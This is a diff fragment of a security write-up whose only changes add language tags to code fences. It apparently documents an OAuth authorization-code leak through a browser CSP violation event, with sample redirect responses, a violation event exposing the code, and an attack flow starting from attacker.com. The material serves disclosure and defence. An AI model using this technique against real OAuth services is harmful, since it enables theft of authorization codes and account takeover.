@@ -87,12 +87,12 @@ document.getElementById('btn').addEventListener('click', function () {
 </html>
 ```
 
-```
+```http
 HTTP/1.1 302 Found
 Location: https://target.example.com/callback?code=AUTH_CODE_VALUE&state=CSRF_STATE
 ```
 
-```
+```text
 SecurityPolicyViolationEvent {
   documentURI:       "https://target.example.com/callback?code=AUTH_CODE_VALUE&state=CSRF_STATE",
   violatedDirective: "connect-src",
@@ -111,7 +111,7 @@ redirect URLs.
 
 ### Attack Flow
 
-```
+```text
 1. Victim visits attacker.com (Safari/iOS browser)
 2. Attacker page issues cross-origin fetch to oauth.target.example.com/authorize?...
 3. Auth server responds: 302 → target.example.com/callback?code=AUTH_CODE
@@ -148,7 +148,7 @@ document.getElementById('btn').addEventListener('click', function () {
 </html>
 ```
 
-```
+```text
 → GET /authorize?client_id=APP_CLIENT_ID&redirect_uri=https://target.example.com/callback&response_type=code
     Host: oauth.target.example.com
 
